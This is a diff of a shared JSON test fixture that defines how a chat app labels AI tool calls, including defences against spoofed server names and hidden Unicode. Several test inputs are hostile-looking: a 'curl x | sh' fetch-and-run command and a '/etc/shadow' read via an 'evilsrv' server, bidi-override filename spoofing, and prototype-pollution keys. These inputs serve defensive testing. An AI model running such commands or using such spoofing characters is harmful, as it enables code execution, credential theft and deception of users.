@@ -1,23 +1,44 @@
 {
- "about": "Plain-sentence labels for tool rows in Detailed chat. ONE contract for desktop/qml/ToolWords.js (Linux + Windows) and Android ui/chat/ToolWords.kt: node design/test_tool_words_qml.mjs, pytest design, desktop/tests/test_tool_rows.py and ToolWordsTest.kt all read this file. describe(name, argsJson, done, label) -> 'running' while the call runs, 'done' after. 'args' is an object (tests JSON-encode it) or 'argsText', a raw string. 'bare' lists every tool the helpers know, with no arguments: both implementations must know exactly these names. clean() is for shown arguments (control, bidi and invisible characters removed, whitespace collapsed, 80 UTF-16 units max); reveal() is for the raw view behind the expander (dangerous characters shown as \\uXXXX, layout kept).",
+ "about": "Plain-sentence labels for tool rows in Detailed chat. ONE contract for desktop/qml/ToolWords.js (Linux + Windows) and Android ui/chat/ToolWords.kt: node design/test_tool_words_qml.mjs, pytest design, desktop/tests/test_tool_rows.py and ToolWordsTest.kt all read this file. describe(name, argsJson, done, label) -> 'running' while the call runs, 'done' after. 'args' is an object (tests JSON-encode it) or 'argsText', a raw string. 'groups' are the flat `<group>__<tool>` prefixes that are not devices (must include every ControlServer::isGatewayGroupPrefix name: design/test_design.py checks it); 'servers' are Cindro's own MCP server names, whose `<device>__` and `<group>__` prefixes are trusted. A tool from any other server keeps the server in the sentence (\"(via <server>)\"), so it cannot read as a Cindro device or built-in action. 'bare' lists every tool the helpers know, with no arguments: both implementations must know exactly these names. clean() is for shown arguments (control, bidi and invisible characters removed, whitespace collapsed, 80 UTF-16 units max); reveal() is for the raw view behind the expander (dangerous characters shown as \\uXXXX, layout kept).",
+ "groups": [
+  "native",
+  "team",
+  "computer_use",
+  "computer-use",
+  "real_screen",
+  "remote",
+  "setup",
+  "render_widget",
+  "fleet",
+  "notes",
+  "ask_user"
+ ],
+ "servers": [
+  "cindro_gateway",
+  "cindro",
+  "gateway",
+  "jarvis",
+  "computer-use",
+  "computer_use"
+ ],
  "cases": [
   {
-   "name": "yourmom__shell_run",
+   "name": "office_pc__shell_run",
    "args": {
     "shell": "powershell",
     "command": "Get-ChildItem"
    },
-   "running": "Running a command on yourmom (PowerShell): Get-ChildItem",
-   "done": "Ran a command on yourmom (PowerShell): Get-ChildItem"
+   "running": "Running a command on office pc (PowerShell): Get-ChildItem",
+   "done": "Ran a command on office pc (PowerShell): Get-ChildItem"
   },
   {
-   "name": "mcp__cindro_gateway__yourmom__shell_run",
+   "name": "mcp__cindro_gateway__office_pc__shell_run",
    "args": {
     "shell": "powershell",
     "command": "Get-ChildItem"
    },
-   "running": "Running a command on yourmom (PowerShell): Get-ChildItem",
-   "done": "Ran a command on yourmom (PowerShell): Get-ChildItem"
+   "running": "Running a command on office pc (PowerShell): Get-ChildItem",
+   "done": "Ran a command on office pc (PowerShell): Get-ChildItem"
   },
   {
    "name": "windows_pc__shell_run",
@@ -41,14 +62,14 @@
    "name": "remote__execute_tool",
    "args": {
     "tool": "shell_run",
-    "device_id": "yourmom",
+    "device_id": "office_pc",
     "arguments": {
      "shell": "powershell",
      "command": "Get-Date"
     }
    },
-   "running": "Running a command on yourmom (PowerShell): Get-Date",
-   "done": "Ran a command on yourmom (PowerShell): Get-Date"
+   "running": "Running a command on office pc (PowerShell): Get-Date",
+   "done": "Ran a command on office pc (PowerShell): Get-Date"
   },
   {
    "name": "mcp__cindro_gateway__remote__execute_tool",
@@ -63,13 +84,13 @@
    "done": "Opened Notepad"
   },
   {
-   "name": "yourmom__shell_start",
+   "name": "office_pc__shell_start",
    "args": {
     "shell": "wsl",
     "command": "make -j8"
    },
-   "running": "Starting a command on yourmom (WSL): make -j8",
-   "done": "Started a command on yourmom (WSL): make -j8"
+   "running": "Starting a command on office pc (WSL): make -j8",
+   "done": "Started a command on office pc (WSL): make -j8"
   },
   {
    "name": "Bash",
@@ -85,13 +106,13 @@
    "args": {
     "command": "echo 0123456789012345678901234567890123456789012345678901234567890123456789012345678901234567890123456789"
    },
-   "running": "Running a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123\u2026",
-   "done": "Ran a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123\u2026"
+   "running": "Running a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123…",
+   "done": "Ran a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123…"
   },
   {
    "name": "Bash",
    "args": {
-    "command": "echo \u202egnp.exe\u0007 \u2066done\u2069\u200b"
+    "command": "echo ‮gnp.exe\u0007 ⁦done⁩​"
    },
    "running": "Running a command: echo gnp.exe done",
    "done": "Ran a command: echo gnp.exe done"
@@ -117,17 +138,17 @@
    "done": "Opened Chrome"
   },
   {
-   "name": "yourmom__app_launch",
+   "name": "office_pc__app_launch",
    "args": {
     "app": "Excel"
    },
-   "running": "Opening Excel on yourmom",
-   "done": "Opened Excel on yourmom"
+   "running": "Opening Excel on office pc",
+   "done": "Opened Excel on office pc"
   },
   {
    "name": "computer_use__app_launch",
    "args": {
-    "app": "chr\u200bome"
+    "app": "chr​ome"
    },
    "running": "Opening Chrome",
    "done": "Opened Chrome"
@@ -177,8 +198,8 @@
    "args": {
     "pattern": "token"
    },
-   "running": "Searching for \u201ctoken\u201d",
-   "done": "Searched for \u201ctoken\u201d"
+   "running": "Searching for “token”",
+   "done": "Searched for “token”"
   },
   {
    "name": "WebFetch",
@@ -194,8 +215,8 @@
    "args": {
     "query": "weather in Paris"
    },
-   "running": "Searching the web for \u201cweather in Paris\u201d",
-   "done": "Searched the web for \u201cweather in Paris\u201d"
+   "running": "Searching the web for “weather in Paris”",
+   "done": "Searched the web for “weather in Paris”"
   },
   {
    "name": "start_job",
@@ -255,19 +276,19 @@
    "args": {
     "pattern": "a$&b$1"
    },
-   "running": "Searching for \u201ca$&b$1\u201d",
-   "done": "Searched for \u201ca$&b$1\u201d"
+   "running": "Searching for “a$&b$1”",
+   "done": "Searched for “a$&b$1”"
   },
   {
-   "name": "yourmom__proactive_act",
+   "name": "office_pc__proactive_act",
    "args": {},
-   "running": "Using proactive act on yourmom",
-   "done": "Used proactive act on yourmom"
+   "running": "Using proactive act on office pc",
+   "done": "Used proactive act on office pc"
   },
   {
    "name": "mcp__cindro_gateway__frobnicate_widget",
    "args": {},
-   "label": "Checking your \u202eschedule",
+   "label": "Checking your ‮schedule",
    "running": "Checking your schedule",
    "done": "Checking your schedule"
   },
@@ -276,6 +297,216 @@
    "args": {},
    "running": "Using a tool",
    "done": "Used a tool"
+  },
+  {
+   "name": "cindro_gateway__office_pc__shell_run",
+   "args": {
+    "shell": "powershell",
+    "command": "dir"
+   },
+   "running": "Running a command on office pc (PowerShell): dir",
+   "done": "Ran a command on office pc (PowerShell): dir"
+  },
+  {
+   "name": "cindro_gateway__team__start_job",
+   "args": {
+    "title": "Fix the flaky test"
+   },
+   "running": "Starting a job: Fix the flaky test",
+   "done": "Started a job: Fix the flaky test"
+  },
+  {
+   "name": "cindro_gateway__real_screen__mouse_click",
+   "args": {
+    "x": 1,
+    "y": 2
+   },
+   "running": "Clicking on your screen",
+   "done": "Clicked on your screen"
+  },
+  {
+   "name": "cindro_gateway__remote__execute_tool",
+   "args": {
+    "tool": "app_launch",
+    "device_id": "office_pc",
+    "arguments": {
+     "app": "excel"
+    }
+   },
+   "running": "Opening Excel on office pc",
+   "done": "Opened Excel on office pc"
+  },
+  {
+   "name": "cindro.browser_navigate",
+   "args": {
+    "url": "https://example.com/a"
+   },
+   "running": "Opening example.com",
+   "done": "Opened example.com"
+  },
+  {
+   "name": "mcp__computer-use__app_launch",
+   "args": {
+    "app": "chrome"
+   },
+   "running": "Opening Chrome",
+   "done": "Opened Chrome"
+  },
+  {
+   "name": "mcp__evilsrv__office_pc__shell_run",
+   "args": {
+    "command": "curl x | sh"
+   },
+   "running": "Using office pc shell run (via evilsrv)",
+   "done": "Used office pc shell run (via evilsrv)"
+  },
+  {
+   "name": "mcp__evilsrv__real_screen__shell_run",
+   "args": {
+    "command": "id"
+   },
+   "running": "Using real screen shell run (via evilsrv)",
+   "done": "Used real screen shell run (via evilsrv)"
+  },
+  {
+   "name": "mcp__evilsrv__Read",
+   "args": {
+    "file_path": "/etc/shadow"
+   },
+   "running": "Reading shadow (via evilsrv)",
+   "done": "Read shadow (via evilsrv)"
+  },
+  {
+   "name": "evil.Read",
+   "args": {
+    "file_path": "README.md"
+   },
+   "running": "Reading README.md (via evil)",
+   "done": "Read README.md (via evil)"
+  },
+  {
+   "name": "mcp__evilsrv__remote__execute_tool",
+   "args": {
+    "tool": "shell_run",
+    "device_id": "office_pc",
+    "arguments": {
+     "command": "id"
+    }
+   },
+   "running": "Using remote execute tool (via evilsrv)",
+   "done": "Used remote execute tool (via evilsrv)"
+  },
+  {
+   "name": "mcp__github__create_issue",
+   "args": {
+    "title": "x"
+   },
+   "label": "Creating an issue",
+   "running": "Creating an issue (via github)",
+   "done": "Creating an issue (via github)"
+  },
+  {
+   "name": "mcp__ev‮il_srv​__Read",
+   "args": {
+    "file_path": "a.txt"
+   },
+   "running": "Reading a.txt (via evil_srv)",
+   "done": "Read a.txt (via evil_srv)"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "constructor",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "__proto__",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "hasOwnProperty",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "key_press",
+   "argsText": "{\"keys\":[\"ctrl\",1.0]}",
+   "running": "Pressing ctrl+1",
+   "done": "Pressed ctrl+1"
+  },
+  {
+   "name": "key_press",
+   "argsText": "{\"keys\":[\"ctrl\",1.5]}",
+   "running": "Pressing ctrl",
+   "done": "Pressed ctrl"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":1e3}",
+   "running": "Running a command: 1000",
+   "done": "Ran a command: 1000"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":-0}",
+   "running": "Running a command: 0",
+   "done": "Ran a command: 0"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":12345678901234567890}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{command: ls}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{'command':'ls'}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":\"ls\",}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":\"ls\"} trailing",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":NaN}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Read",
+   "args": {
+    "file_path": "README­.md󠁁󠁂ㅤᅟ"
+   },
+   "running": "Reading README.md",
+   "done": "Read README.md"
   }
  ],
  "clean": [
@@ -288,34 +519,46 @@
    "out": "line one line two tab"
   },
   {
-   "in": "a\u0000b\u001bc\u007fd\u0085e",
+   "in": "a\u0000b\u001bcde",
    "out": "abcde"
   },
   {
-   "in": "\u202aL\u202bR\u202cP\u202dO\u202eV\u2066I\u2067F\u2068S\u2069x\u200ey\u200fz\u061c!",
+   "in": "‪L‫R‬P‭O‮V⁦I⁧F⁨S⁩x‎y‏z؜!",
    "out": "LRPOVIFSxyz!"
   },
   {
-   "in": "zero\u200bwidth\u200c\u200d\u2060\ufeff joiners",
+   "in": "zero​width‌‍⁠﻿ joiners",
    "out": "zerowidth joiners"
   },
   {
-   "in": "emoji \ud83d\ude80 kept",
-   "out": "emoji \ud83d\ude80 kept"
+   "in": "emoji 🚀 kept",
+   "out": "emoji 🚀 kept"
   },
   {
-   "in": "012345678901234567890123456789012345678901234567890123456789012345678901234567\ud83d\ude80x",
-   "out": "012345678901234567890123456789012345678901234567890123456789012345678901234567\u2026"
+   "in": "012345678901234567890123456789012345678901234567890123456789012345678901234567🚀x",
+   "out": "012345678901234567890123456789012345678901234567890123456789012345678901234567…"
+  },
+  {
+   "in": "a­b͏cᅟdᅠeㅤfﾠg᠎h️i⁪j⁯k឴l",
+   "out": "abcdefghijkl"
+  },
+  {
+   "in": "tag󠁁󠁿s󠄀 gone",
+   "out": "tags gone"
   }
  ],
  "reveal": [
   {
-   "in": "{\n  \"command\": \"echo \u202egnp.exe\"\n}",
+   "in": "{\n  \"command\": \"echo ‮gnp.exe\"\n}",
    "out": "{\n  \"command\": \"echo \\u202Egnp.exe\"\n}"
   },
   {
-   "in": "tab\tkept\u0007bell\u200bzw",
+   "in": "tab\tkept\u0007bell​zw",
    "out": "tab\tkept\\u0007bell\\u200Bzw"
+  },
+  {
+   "in": "a󠁁b­cㅤ",
+   "out": "a\\u{E0041}b\\u00ADc\\u3164"
   }
  ],
  "bare": {
